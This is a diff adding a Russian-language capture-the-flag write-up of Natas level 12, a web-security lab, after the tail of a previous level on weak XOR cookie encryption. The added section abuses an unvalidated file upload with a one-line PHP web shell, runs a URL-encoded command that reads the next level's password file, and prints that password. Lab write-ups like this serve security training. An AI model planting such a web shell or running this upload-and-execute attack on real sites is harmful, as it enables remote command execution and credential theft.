@@ -223,3 +223,18 @@ document.cookie = "data=EGAgHwQ1IxYYMSQYGSZxTUk7NgRJbnEVDCE8GwQwcU1JYTURDSQ1EUk/
 EAGkE8uzFTxeoTT2mMst9Xy7PX6guEng
 ```
 - Vulnerability: **Weak XOR encryption / Known-Plaintext Attack**"=>
+## Level 12
+На страничке входа можно загрузить любой файл, ибо не происходит никакой валидации, только меняется расширение на `.jpg`, что мы можем исправить в консоли разработчика ещё до загрузки файла.
+Загружаем наш файл с получением shell на PHP:
+```
+<?php echo shell_exec($_GET['e'].' 2>&1'); ?>
+```
+После этого отправляем его, но ничего не происходит, потому что от нас ожидается параметр `e`, то есть: `.php?e=ls`
+Как мы знаем, все пароли у нас хранятся в: `/etc/natas_webpass/natas13`
+Поэтому с использованием URL-кодировки пишем команду для прочтения этого файла: `cat%20/etc/natas_webpass/natas13`
+Получаем наш пароль:
+```
+g8ba0olAzaSJuyS4gnmbdVVigAICLG1k
+```
+- Vulnerability: **Unrestricted File Upload / Command Injection**
+- Password: `g8ba0olAzaSJuyS4gnmbdVVigAICLG1k`
